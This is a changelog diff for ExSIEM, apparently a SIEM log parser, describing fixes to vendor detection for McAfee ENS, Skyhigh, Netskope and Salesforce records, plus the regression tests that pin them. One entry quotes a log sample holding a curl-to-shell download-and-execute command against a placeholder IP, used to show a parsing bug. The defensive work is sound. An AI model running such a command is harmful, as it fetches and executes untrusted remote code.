@@ -3,6 +3,21 @@
 All notable changes to ExSIEM will be documented in this file.
 
 
+## [2.1063.0] - 2026-08-20
+
+### Fixed
+
+- **`ENS ` matched the tail of "tokens".** The McAfee/Trellix entry guard listed `ENS ` under `/i` with no left boundary, so any word ending in "ens" before a space — tokens, screens, opens, happens, listens — claimed the record. An HAProxy access log ending `"POST /v1/tokens HTTP/2.0"` was rendered as `McAfee event `: empty message, source `mcafee-ens`, category `web_filtering`, status dropped. The same expression sits one line further on in the product classifier, where it could file a genuine ePO record under the wrong McAfee product because of an unrelated word in its message. ENS is an initialism and is now matched case-sensitively on both boundaries.
+- **A Netskope alert reported as Skyhigh.** The Skyhigh CASB gate resolved `service` from `obj.app` — every CASB's spelling, not Skyhigh's — and accepted a `user` in place of a policy name, which amounts to "any JSON with a type, an app and a user". A Netskope DLP alert matched it and was attributed to a different vendor, with `srcip` dropped. Netskope's own parser had declined it first: an alert record carries neither `risk_level_id` nor `appcategory`, but does carry `alert_type`, `ccl`, `dlp_incident_id` and `access_method` — Netskope's own vocabulary, not markers invented to make a probe match.
+- **`policy="?"` is not a policy.** Skyhigh rendered a literal `?` for any field the record lacked, so an absent policy arrived as a string an analyst can search for and a rule can match. It also read no source address at all, on a CASB record whose purpose is to say where the access came from.
+- **A shell command filed as a user agent.** The Apache-combined fallback accepted any trailing quoted string that merely *contained* `curl`, `wget` or `python`. A Docker exec line ending `cmd="/bin/sh -c curl http://203.0.113.66/a.sh | sh"` therefore turned a download-and-execute into `fields.userAgent`. Real agents are `Product/version` and begin with the product token; `curl/7.68.0` still reads as one.
+- **Salesforce stated an outcome the record did not.** `status=ok` was written onto every ReportExport, so a failed export and one that reports no status read identically. And `LoginAs` dropped `DELEGATED_USER_NAME`, the entire content of an impersonation event — an administrator opening a session as another account sat at `info`, indistinguishable from that account's own login. The operator stays in the user column; the impersonated account is now the message and `fields.targetUser`.
+
+### Gates
+
+- parser-universe block **3by**, sixteen assertions through `parseLogLine`. Each of the four fixes fails on revert and none crashes. The block also pins what the tightenings must not cost: a real ENS threat event is still claimed, Skyhigh's own documented shape still parses (with its address), `curl/7.68.0` is still a user agent, and an ordinary Salesforce login is still `info`.
+- Ledger: **151 fixed, 2 open**.
+
 ## [2.1062.0] - 2026-08-20
 
 Build 52's external audit closed with five confirmed P2 findings and no P1s. All five are fixed here. Each one is reproduced first, and the reproduction is what the test now holds.
